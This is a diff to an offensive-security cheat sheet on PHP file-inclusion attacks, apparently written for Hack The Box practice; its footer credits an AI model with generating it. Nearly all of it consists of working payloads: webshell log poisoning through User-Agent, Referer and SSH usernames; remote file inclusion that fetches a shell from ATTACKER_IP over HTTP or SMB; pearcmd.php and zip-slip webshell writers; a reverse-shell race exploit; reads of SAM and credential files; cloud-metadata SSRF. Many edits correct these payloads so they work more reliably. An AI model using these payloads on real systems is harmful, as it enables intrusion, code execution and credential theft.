@@ -38,7 +38,7 @@ Web app dynamically includes files based on user input. LFI = local files, RFI =
 ?file=/proc/self/environ
 
 # Windows  
-?file=C:\Windows\boot.ini
+?file=C:\Windows\win.ini                       # boot.ini only exists on XP/2003 — win.ini is the modern canary
 ?file=C:\Windows\System32\drivers\etc\hosts
 ?file=C:\inetpub\wwwroot\web.config
 ```
@@ -56,15 +56,16 @@ Web app dynamically includes files based on user input. LFI = local files, RFI =
 App prepends/appends strings: `include('lang/' . $_GET['file'] . '.php')`
 
 ```bash
-?file=../../../etc/passwd%00           # Null byte (legacy PHP < 5.3)
-?file=../../../etc/passwd/./././[...]  # Path truncation (2048+ chars)
+?file=../../../etc/passwd%00           # Null byte (PHP < 5.3.4)
+?file=../../../etc/passwd/./././[...]  # Path truncation (4096-byte path limit, PHP < 5.3)
 ```
 
 ### Second-Order LFI
 
-Inject payload into DB/log → trigger inclusion later
-- Upload filename: `../../etc/passwd`
-- User profile: `<?php system('id'); ?>`
+A value you control is **stored**, and a *different* feature later builds a file path from it — so the traversal fires in code you never sent it to directly.
+- Register the username `../../../etc/passwd`; a later "download my avatar" endpoint builds `/profiles/<username>/avatar.png` and reads it.
+- Upload a file whose stored **name** is `../../x` and trigger a feature that opens it by name.
+- Test every field that is later used as a filename (username, uploaded filename, "export" names), not only parameters that look like paths.
 
 ---
 
@@ -254,7 +255,7 @@ ssh2.exec://<user>:<pass>@<host>:<port>/<command>
 
 > [!warning] **Opening the stream IS the execution — the return value is a trap.** `ssh2.exec://` runs the command as a *side effect of opening the stream*. If the app `echo`s the opened handle you get `Resource id #5`, **not** the command's output — and you never need the output anyway. Two consequences that will burn you if you don't internalise them:
 > - **A `Resource id #N` means the stream OPENED — i.e. the SSH connection succeeded and your creds authenticated.** It does **not** mean your command ran successfully. (Bad auth returns `false`; `echo false` prints *nothing*, so "empty after the wrapper echoes" = auth failed, "`Resource id #N`" = connected.) **Stream-open success and command success are different things — from here every failure looks identical to success.**
-> - **You will never see command output.** Judge execution by an **out-of-band side effect** (a callback / DNS lookup), never by the page.
+> - **If the app only echoes the handle, you never see command output.** (A sink that *reads* the stream — `file_get_contents()`, `readfile()` — does return the output.) When it's the handle, judge execution by an **out-of-band side effect** (a callback / DNS lookup), never by the page.
 
 **The sink usually mangles your string — find its behaviour first.** These wrappers are reached through some app parameter, and the code around the sink almost always (a) **concatenates a fixed suffix** onto your input (`fopen($_GET['format'] . "files/backup.zip")`) and (b) **echoes what it's about to open** (`Opening: <string>`). That echo is your **oracle** — it shows the exact string handed to `fopen()`, so you can fix encoding/collision problems *before* caring whether anything executed.
 
@@ -383,8 +384,10 @@ curl -s "http://<TARGET>/?file=/proc/self/maps" | head
 # Exploitation — use the published PoC rather than hand-rolling the heap grooming
 git clone https://github.com/ambionics/cnext-exploits
 cd cnext-exploits
-python3 cnext-exploit.py 'http://<TARGET>/index.php?file=' 'id'
-# The script needs the LFI parameter to be the LAST thing in the URL
+# The stock Remote class POSTs file=<path> to the URL (Remote.send: session.post(url, data={"file": path})).
+# EDIT Remote.send()/download() to match YOUR sink (GET vs POST, param name, how the
+# content comes back) before running — it's a template, not a turnkey scanner.
+python3 cnext-exploit.py 'http://<TARGET>/index.php' 'id'
 ```
 
 > [!note] Patched in glibc 2.40 (and backported by distros through 2024). A patched glibc on an otherwise ancient PHP kills this path entirely — check glibc, not PHP, first. Debian/Ubuntu security updates from ~May 2024 onward carry the fix.
@@ -442,7 +445,7 @@ Requires `allow_url_include=On` (disabled by default on modern PHP)
 python3 -m http.server 8001
 
 # Trigger
-http://target.com/?language=http://ATTACKER_IP/shell.php&cmd=id
+http://target.com/?language=http://ATTACKER_IP:8001/shell.php&cmd=id
 ```
 
 ### SMB-Based RFI (Windows)
@@ -455,6 +458,8 @@ impacket-smbserver -smb2support share $(pwd)
 ?file=\\ATTACKER_IP\share\shell.php&cmd=whoami
 ?file=//ATTACKER_IP/share/shell.php&cmd=whoami
 ```
+
+> [!tip] On a **Windows** PHP host a UNC path is a *filesystem* path, not a URL wrapper, so it does **not** need `allow_url_include`. SMB is the RFI that still works when HTTP RFI is off. Outbound 445 is often blocked at the perimeter, but inside a lab or internal network it usually isn't.
 
 ### RFI Limitations
 
@@ -541,22 +546,25 @@ C:\xampp\apache\logs\error.log
 # 1. Read log
 ?file=../../../../var/log/apache2/access.log
 
-# 2. Poison via User-Agent
-curl -A '<?php system($_GET["cmd"]); ?>' http://target.com/
+# 2. Poison via User-Agent — SINGLE quotes inside the PHP (see warning below)
+curl -A "<?php system(\$_GET['cmd']); ?>" http://target.com/
 
 # 3. Include and execute
 ?file=../../../../var/log/apache2/access.log&cmd=id
 ```
 
+> [!warning] **Use single quotes inside a log payload; one bad request ruins the log.** Apache's `combined` format writes a `"` in the User-Agent as `\"`. So `$_GET["cmd"]` lands in the log as `$_GET[\"cmd\"]`, and PHP throws a **parse error** on it (both verified on Apache 2.4.68 / PHP 8). PHP parses the *whole* file, so that error kills every later include of the log until it rotates. Get the payload right the first time: single quotes, or `$_GET[0]` with no quotes at all.
+
+> [!note] **Can the web user even read the log?** On Debian/Ubuntu/Kali `/var/log/apache2` is `root:adm 750`, so `www-data` usually **can't** read `access.log` (verified on Kali). Log poisoning lands on misconfigured hosts, XAMPP/Windows, containers that log to a world-readable path, or a process running as a more privileged user. RHEL-family path: `/var/log/httpd/access_log`. If the logs aren't readable, try `/proc/self/fd/N` (below).
+
 **Other injection points:**
 
 ```bash
-# Referer
-curl -H 'Referer: <?php system("id"); ?>' http://target.com/
-
-# Cookie
-curl -H 'Cookie: <?php system("whoami"); ?>' http://target.com/
+# Referer — logged by the default combined format
+curl -e "<?php system('id'); ?>" http://target.com/
 ```
+
+> [!note] The `Cookie` header is **not** written by Apache's default `combined`/`common` formats (verified), so a cookie payload only lands if the target uses a custom `LogFormat` with `%{Cookie}i`. The request line (URI) and `Referer` are always logged. The URI is URL-encoded in the log, though, so `Referer`/`User-Agent` are the clean injection points.
 
 ### PHP Sessions
 
@@ -574,8 +582,9 @@ C:\Windows\Temp\sess_[PHPSESSID]
 # 1. Get session ID
 PHPSESSID=nhhv8i0o6ua4g88bkdl9u1fdsd
 
-# 2. Poison session data
-?name=<?php system($_GET["cmd"]); ?>
+# 2. Poison session data — use whichever parameter the APP stores in $_SESSION
+#    (read the session file first to see which of your values appear in it; on HTB it's ?language=)
+?language=<?php system($_GET['cmd']); ?>
 
 # 3. Include
 ?file=/var/lib/php/sessions/sess_nhhv8i0o6ua4g88bkdl9u1fdsd&cmd=id
@@ -587,25 +596,25 @@ PHPSESSID=nhhv8i0o6ua4g88bkdl9u1fdsd
 
 ```bash
 C:\inetpub\logs\LogFiles\W3SVC1\       # Default IIS log dir
-C:\Windows\System32\LogFiles\W3SVC1\    # Alternate path
-# Log files named by date: ex[YYMMDD].log (e.g., ex250223.log)
-# Check current date for the right file
+C:\Windows\System32\LogFiles\W3SVC1\    # IIS 6 and older
+# Daily files: u_exYYMMDD.log (u_ = UTF-8 logging, the default since IIS 7.5); exYYMMDD.log on older/ANSI configs
 ```
 
 **Attack:**
 
 ```bash
 # 1. Read IIS log (need to guess/know the date-based filename)
-?file=C:\inetpub\logs\LogFiles\W3SVC1\ex250223.log
+?file=C:\inetpub\logs\LogFiles\W3SVC1\u_ex250223.log
 
-# 2. Poison via User-Agent (same technique as Apache)
-curl -A '<?php system($_GET["cmd"]); ?>' http://target.com/
+# 2. Poison via User-Agent — NO SPACES: W3C logging writes spaces in the UA as "+",
+#    and "<?php+system" is not a valid open tag. The short echo tag needs no space:
+curl -A '<?=system($_GET[0])?>' http://target.com/
 
 # 3. Include and execute
-?file=C:\inetpub\logs\LogFiles\W3SVC1\ex250223.log&cmd=whoami
+?file=C:\inetpub\logs\LogFiles\W3SVC1\u_ex250223.log&0=whoami
 ```
 
-**Note:** IIS logs use W3C format by default, which logs User-Agent, URI, and query strings. All are injection points.
+**Note:** IIS logs use W3C extended format by default, which logs User-Agent, URI stem and query string. Spaces become `+` in the UA field, so keep payloads space-free.
 
 ### /proc/self/fd/ Poisoning
 
@@ -657,12 +666,18 @@ curl -A '<?php system($_GET["cmd"]); ?>' "http://target.com/?file=/proc/self/env
 /var/log/auth.log       # Debian/Ubuntu
 /var/log/secure         # RedHat/CentOS
 
-# Poison via username
-ssh '<?php system($_GET["cmd"]); ?>'@target.com
+# Poison via username. A modern OpenSSH CLIENT refuses this on the command line
+# ("remote username contains invalid characters", both user@host and -l; verified on 10.5).
+# A quoted User in a config file is not checked the same way (verified):
+printf 'Host t\n  HostName target.com\n  User "<?php system($_GET[0]); ?>"\n' > /tmp/sshcfg
+ssh -F /tmp/sshcfg t                      # auth fails — the attempt is what gets logged
+# (or send the username from paramiko, which does no such validation)
 
 # Include
-?file=/var/log/auth.log&cmd=whoami
+?file=/var/log/auth.log&0=whoami
 ```
+
+> [!note] Two reasons this often has nothing to include. (1) `auth.log`/`secure` are readable only by root/`adm`. (2) **Debian 12+ no longer installs rsyslog by default**, so failed logins go only to the binary systemd journal and there is no `auth.log` at all.
 
 ### Mail Spool Poisoning (SMTP → LFI = RCE)
 
@@ -688,6 +703,8 @@ QUIT
 ```
 
 **Spool locations:** `/var/mail/<user>`, `/var/spool/mail/<user>`. Enumerate valid local users from `/etc/passwd` (via the LFI) or SMTP `VRFY`/`RCPT`.
+
+> [!warning] Spool files are `0660 <user>:mail`. The include only works if the **web process runs as that user** or is in the `mail` group. On *Trick* the PHP-FPM pool ran as `michael`, which is exactly why his spool was includable. Mail a user the web process *is*, so check `/proc/self/status` (`Uid:`) via the LFI first.
 Full SMTP side — netcat vs `swaks`, user enumeration: [[SMTP]].
 
 ### Mail Logs
@@ -695,8 +712,8 @@ Full SMTP side — netcat vs `swaks`, user enumeration: [[SMTP]].
 Distinct from spool poisoning above — here you inject into the mail *log*, not a delivered message body.
 
 ```bash
-/var/log/mail.log             # Linux — poison via a crafted MAIL FROM / HELO / subject, then include
-C:\inetpub\mailroot\Pickup\   # Windows (if SMTP installed)
+/var/log/mail.log             # Linux — poison via a crafted MAIL FROM / HELO, then include (same perms caveat as auth.log)
+C:\Windows\System32\LogFiles\SMTPSVC1\   # Windows IIS SMTP service logs (mailroot\Pickup is a drop folder, not a log)
 ```
 
 ---
@@ -713,7 +730,8 @@ curl -s http://target.com/phpinfo.php | grep -i "upload_tmp_dir\|_FILES"
 
 # 2. Use the phpinfo LFI race PoC
 # Download: https://github.com/roughiz/lfito_rce
-python lfito_rce.py -l "http://target.com/?file=" -p "http://target.com/phpinfo.php"
+python3 lfito_rce.py -a 1 -l "http://target.com/?file=" -i "http://target.com/phpinfo.php" --lhost 10.10.14.5 --lport 9001
+#   -a 1 = phpinfo race (2 = controlled-log mode)   -i = phpinfo URL   --lhost/--lport REQUIRED (it delivers a reverse shell)
 
 # Manual approach — send multipart upload + LFI simultaneously in a loop
 # phpinfo() shows the temp filename (e.g. /tmp/phpXXXXXX) in the upload section
@@ -726,21 +744,22 @@ python lfito_rce.py -l "http://target.com/?file=" -p "http://target.com/phpinfo.
 
 ## pearcmd.php LFI → RCE (PHP Docker / pecl installs)
 
-`pearcmd.php` ships with PHP in Docker images and some default installs. If reachable via LFI, you can abuse its `--install-dir` parameter to write a webshell.
+`pearcmd.php` ships with the official PHP Docker images (`/usr/local/lib/php/pearcmd.php`) and some pecl installs. If an LFI can include it **and `register_argc_argv` is On**, PHP builds `$_SERVER['argv']` from the **raw query string split on `+`**. PEAR then treats your URL as a command line, and its `config-create` command writes a file with content you choose.
 
 ```bash
-# Check if pearcmd.php is reachable
-?file=/usr/local/lib/php/pearcmd.php
+# Precondition: register_argc_argv=On. The php.ini-production default is Off, but the official
+# Docker images ship WITHOUT a php.ini, so PHP's built-in default (On) applies there.
 
-# Trigger via query string — write webshell to web root
-?file=/usr/local/lib/php/pearcmd.php&+install-dir=/var/www/html&+install-plugins-dir=/var/www/html&+install-headers-dir=/var/www/html&+channel=http://<AttackerIP>/shell.xml&+install
-
-# Simpler — use the config-create command to write arbitrary content
-?file=/usr/local/lib/php/pearcmd.php&+config-create+/&/<?php+system($_GET["cmd"]);?>+/var/www/html/shell.php
-
-# Then execute
-curl "http://target.com/shell.php?cmd=id"
+# config-create <root-path> <file>: the root path ends up inside the written config file,
+# so put the PHP in it. No spaces anywhere — "+" is the argv separator.
+# Original research form (Phith0n), writing to /tmp then including it:
+curl -s 'http://target.com/index.php?+config-create+/&file=/usr/local/lib/php/pearcmd.php&/<?=system($_GET[0])?>+/tmp/x.php'
+curl -s 'http://target.com/index.php?file=/tmp/x.php&0=id'
 ```
+
+> [!warning] **Send `<` `>` raw.** argv comes from the *undecoded* query string, so a browser's automatic `%3C?=...?%3E` is written literally and never runs. curl and Burp Repeater send it unencoded. No spaces or `+` inside the PHP: use `<?=…?>` (no space after the tag) and `$_GET[0]` (no quotes needed).
+
+> [!note] The include must hit `pearcmd.php` itself, so the sink can't append `.php` to a path you don't fully control. If it does, use the path without the extension (`…/pearcmd`). PEAR's `install`/`download` commands can also fetch a remote file, but `config-create` needs no egress, so it's the one to try first.
 
 **Common in:** PHP Docker containers (php:7/8-apache, php-fpm images), some HTB machines where `/usr/local/lib/php/pearcmd.php` exists.
 
@@ -856,10 +875,10 @@ C:\Windows\debug\NetSetup.LOG           # Domain join info
 # Credentials & Secrets
 C:\Windows\Panther\Unattend.xml          # Automated install creds (b64 passwords)
 C:\Windows\Panther\unattend\Unattend.xml
-C:\Windows\System32\config\SAM           # Local password hashes (need SYSTEM)
-C:\Windows\repair\SAM                    # Backup SAM (older systems)
+C:\Windows\System32\config\SAM           # LOCKED by the kernel while Windows runs — any read fails, even as SYSTEM
+C:\Windows\repair\SAM                    # XP/2003-era backup copy — readable if present
 C:\Windows\repair\system
-C:\Windows\System32\config\RegBack\SAM   # Registry backup
+C:\Windows\System32\config\RegBack\SAM   # Empty (0-byte) by default since Windows 10 1803 — worth one try
 
 # IIS Configs
 C:\Windows\System32\inetsrv\config\applicationHost.config  # Full IIS config
@@ -906,7 +925,7 @@ In non-PHP stacks, file inclusion bugs are **path traversal → arbitrary file r
 
 ### Nginx Alias Traversal (server-level, any stack)
 
-Misconfigured `alias` without trailing slash on the `location` block:
+The `location` prefix has **no** trailing slash but the `alias` path **does**. Then `/static../x` maps to `<alias>/../x`, **one directory above the alias root**:
 
 ```nginx
 # Vulnerable config
@@ -916,11 +935,12 @@ location /static {
 ```
 
 ```bash
-# Traverse out of the alias root
-curl http://target.com/static../etc/passwd
-curl http://target.com/static../app/.env
-curl http://target.com/static../.env
+# alias /var/www/files/  ->  /static../X  reads  /var/www/X   (the alias dir's PARENT)
+curl --path-as-is http://target.com/static../.env          # /var/www/.env
+curl --path-as-is http://target.com/static../app/config.py # /var/www/app/config.py
 ```
+
+> [!warning] **It only reaches one level up.** `/static../../etc/passwd` is normalised by nginx (the second `..` pops the `/static..` segment) and no longer matches the location, so it returns 404. Verified on nginx 1.30.4: `/static../etc/passwd` served `<parent>/etc/passwd`, while `/static../../etc/passwd` returned 404. So the loot is whatever sits **beside** the alias dir (source, `.env`, `.git/`, backups), not `/etc/passwd`. Find candidates by fuzzing one level: `ffuf -u http://t/static../FUZZ -w ...`.
 
 ---
 
@@ -1059,14 +1079,7 @@ bin/<App>.dll               # Compiled assembly — decompile with dotPeek/ILSpy
 global.asax
 ```
 
-**IIS short filename (8.3) enumeration:**
-
-```bash
-# Tilde enumeration to reveal hidden files/directories
-curl "http://target.com/~1/" -v     # Check for IIS short name vuln
-# Tool: IIS-ShortName-Scanner
-java -jar iis_shortname_scanner.jar 2 20 http://target.com/
-```
+**IIS short filename (8.3) enumeration** is useful for finding the file names to read. The detection logic and the `shortscan` / IIS-ShortName-Scanner workflow are in [[Attacking Common Applications#IIS Tilde (8.3 Short Name) Enumeration]].
 
 **RCE path:** `web.config` → `machineKey` → ViewState deserialization (`ysoserial.net`). Full chain in [[Non-PHP Web App Attacks]].
 
@@ -1105,11 +1118,13 @@ Malicious ZIP with path-traversal filenames — extracts files to arbitrary loca
 python3 -c "
 import zipfile
 with zipfile.ZipFile('evil.zip', 'w') as z:
-    z.write('/etc/passwd', '../../evil_shell.php')
+    z.writestr('../../../var/www/html/x.php', '<?php system($_GET[0]); ?>')   # arcname carries the traversal
 "
 
 # Or use evilarc
-python evilarc.py shell.php -o evil.zip -p '../../../var/www/html/' -d 5
+python2 evilarc.py shell.php -o unix -p 'var/www/html/' -d 5 -f evil.zip
+#   -o = OS (unix|win, default win)  -d = how many ../  -p = path after the traversal  -f = output (zip/jar/tar/tgz)
+#   evilarc is Python 2 (print statements) — run it with python2
 
 # Upload and trigger extraction — if app extracts to web root, shell is accessible
 ```
@@ -1141,9 +1156,9 @@ Full exploitation detail for each path in [[Non-PHP Web App Attacks]].
 | `include()` / `include_once()` | ✅ | ✅ | ✅ |
 | `require()` / `require_once()` | ✅ | ✅ | ✅ |
 | `file_get_contents()` | ✅ | ❌ | ✅ |
-| `fopen()` / `file()` | ✅ | ❌ | ❌ |
+| `fopen()` / `file()` | ✅ | ❌ | ✅ |
 
-`include` and `require` behave identically for inclusion (both honor `allow_url_include` for Remote/RFI); the only difference is `require` throws a fatal error on failure while `include` emits a warning. "Remote" for `file_get_contents` needs `allow_url_fopen=On`.
+`include` and `require` behave identically for inclusion (both honor `allow_url_include` for Remote/RFI); the only difference is `require` throws a fatal error on failure while `include` emits a warning. "Remote" for the read functions needs only `allow_url_fopen=On`, which is **on by default**. HTB's version of this table marks `fopen()`/`file()` as non-remote, but both fetch `http://` URLs (verified on PHP 8 with the default `allow_url_fopen=1`). That makes them SSRF sinks.
 
 ### NodeJS
 
@@ -1157,10 +1172,11 @@ Full exploitation detail for each path in [[Non-PHP Web App Attacks]].
 
 | Function | Read | Execute | Remote |
 |----------|:----:|:-------:|:------:|
-| `<jsp:include>` (runtime) | ✅ | ❌ | ❌ |
-| `<%@ include %>` (static/translation-time) | ✅ | ✅ | ❌ |
+| `<jsp:include page>` (runtime) | ✅ | ✅ (if the target is itself a JSP) | ❌ |
+| `<%@ include file %>` (static/translation-time) | ✅ | ✅ | ❌ |
+| `<c:import url>` (JSTL) | ✅ | ✅ (a JSP URL is executed by the server it lives on) | ✅ |
 
-(`import` in Java is a compile-time statement, not a runtime file-inclusion vector — the JSP directives above are the real inclusion mechanisms.)
+(HTB's "import" row is the JSTL `<c:import>` tag, which fetches arbitrary URLs, including remote ones. It has nothing to do with Java's compile-time `import` statement.)
 
 ### .NET
 
@@ -1204,11 +1220,13 @@ python3 filters_chain_oracle_exploit.py --target http://target/index.php \
   --file '/etc/passwd' --parameter file --verb GET
 
 # POST body / headers / custom match string / offset are supported:
+# --data takes a JSON dict of the OTHER params; --parameter names the one that gets the chain.
+# Default verb is POST; GET works but URL length caps chains at ~135 chars.
 python3 filters_chain_oracle_exploit.py --target http://target/api --parameter file \
-  --file '/var/www/html/config.php' --data 'file=INJECT' --verb POST
+  --file '/var/www/html/config.php' --data '{"action":"preview"}' --verb POST
 ```
 
-> [!tip] This is the tool to reach for the moment you see a **read sink with no reflection** (a "download" or "preview" endpoint that swallows errors). It works over the *error* signal, so a small response-length or status difference between valid/invalid chains is all it needs — no `include`, no `allow_url_include`, no write primitive. Add `--delay` if the target rate-limits; it also has a time-based mode when even the error signal is flat.
+> [!tip] This is the tool to reach for the moment you see a **read sink with no reflection** (a "download" or "preview" endpoint that swallows errors). It works over the *error* signal, so a small response-length or status difference between valid/invalid chains is all it needs — no `include`, no `allow_url_include`, no write primitive. Add `--delay` if the target rate-limits, `--match '<string>'` to set the oracle string yourself, and `--time_based_attack` when even the error signal is flat (all flags verified against the script's argparse).
 
 ### 3. Blind → RCE
 
@@ -1247,7 +1265,8 @@ You can't read output, so **don't try to read the shell's output through the LFI
 - Log file permissions (might not be readable)
 - Log rotation (file changed since poison)
 - Special chars getting escaped/filtered
-- Try different headers (User-Agent, Referer, Cookie)
+- Try a different logged header: User-Agent or Referer. `Cookie` isn't in the default combined format.
+- A double-quoted payload got logged as `\"`, parse error, log is now dead until rotation. Use single quotes.
 
 **Can't find web root:**
 - Check error messages for path disclosure
@@ -1300,7 +1319,7 @@ Some LFI vulns can pivot into Server-Side Request Forgery when the underlying fu
 ?file=http://10.0.0.1:9200/_cluster/health  # Elasticsearch
 
 # Cloud metadata endpoints (if target is cloud-hosted)
-?file=http://169.254.169.254/latest/meta-data/              # AWS
+?file=http://169.254.169.254/latest/meta-data/              # AWS — IMDSv1 only (IMDSv2 needs a PUT token; increasingly the default)
 ?file=http://169.254.169.254/metadata/instance?api-version=2021-02-01  # Azure (needs Metadata:true header - may not work via LFI)
 ?file=http://169.254.169.254/computeMetadata/v1/            # GCP (needs Metadata-Flavor:Google header)
 ```
@@ -1361,21 +1380,22 @@ cat /proc/net/tcp | awk '{print $2}' | grep -v local
 | Inject code (needs allow_url_include) | `?file=data://text/plain,<?php phpinfo(); ?>` |
 | POST payload via php://input | `curl -X POST -d '<?php system($_GET["cmd"]); ?>' 'http://target.com/?language=php://input&cmd=id'` |
 | RCE with no write/upload needed (`include()` sink) | `python3 php_filter_chain_generator.py --chain '<?php system($_GET["cmd"]); ?>'` |
-| RCE from a **read-only** LFI (CVE-2024-2961) | `python3 cnext-exploit.py 'http://target.com/index.php?file=' 'id'` — needs glibc ≤ 2.39 |
+| RCE from a **read-only** LFI (CVE-2024-2961) | edit `Remote.send()` for your sink, then `python3 cnext-exploit.py http://target.com/index.php 'id'` — needs glibc ≤ 2.39 |
 | Check glibc version via LFI | `?file=/proc/self/maps` then read the mapped `libc.so.6` |
 | Zip-based RCE | `?file=zip://uploads/shell.jpg%23shell.php&cmd=id` |
-| RFI shell (allow_url_include=On) | `?language=http://ATTACKER_IP/shell.php&cmd=id` |
-| SMB-based RFI (Windows) | `impacket-smbserver -smb2support share $(pwd)` then `?file=\\ATTACKER_IP\share\shell.php` |
-| Log poisoning via User-Agent | `curl -A '<?php system($_GET["cmd"]); ?>' http://target.com/` then `?file=../../../../var/log/apache2/access.log&cmd=id` |
+| RFI shell (allow_url_include=On) | `?language=http://ATTACKER_IP:8001/shell.php&cmd=id` |
+| SMB-based RFI (Windows, no allow_url_include needed) | `impacket-smbserver -smb2support share $(pwd)` then `?file=\\ATTACKER_IP\share\shell.php` |
+| Log poisoning via User-Agent | `curl -A "<?php system(\$_GET['cmd']); ?>" http://target.com/` (**single** quotes inside) then `?file=../../../../var/log/apache2/access.log&cmd=id` |
+| IIS log poisoning | `curl -A '<?=system($_GET[0])?>' …` (no spaces; IIS logs them as `+`) then `?file=C:\inetpub\logs\LogFiles\W3SVC1\u_exYYMMDD.log&0=whoami` |
 | /proc/self/fd/ brute force | `for i in $(seq 1 25); do curl -s "http://target.com/?file=/proc/self/fd/$i&cmd=id"; done` |
-| pearcmd.php RCE (PHP Docker) | `?file=/usr/local/lib/php/pearcmd.php&+config-create+/&/<?php+system($_GET["cmd"]);?>+/var/www/html/shell.php` |
+| pearcmd.php RCE (PHP Docker, register_argc_argv=On) | `?+config-create+/&file=/usr/local/lib/php/pearcmd.php&/<?=system($_GET[0])?>+/tmp/x.php` (send `<>` raw) then `?file=/tmp/x.php&0=id` |
 | Fuzz for vulnerable params | `ffuf -w burp-parameter-names.txt:FUZZ -u 'http://target.com/?FUZZ=value' -fs 2287` |
 | Fuzz for LFI payloads | `ffuf -w LFI-Jhaddix.txt:FUZZ -u 'http://target.com/?language=FUZZ' -fs 2287 -mc 200` |
-| Nginx alias traversal | `curl http://target.com/static../etc/passwd` |
+| Nginx alias traversal (one level up only) | `curl --path-as-is http://target.com/static../.env` |
 | LFI → SSRF (cloud metadata) | `?file=http://169.254.169.254/latest/meta-data/` |
 
 ---
 
 *Created: 2026-02-27*
-*Updated: 2026-09-18*
-*Model: claude-opus-4-8*
+*Updated: 2026-10-09*
+*Model: claude-opus-5-5*
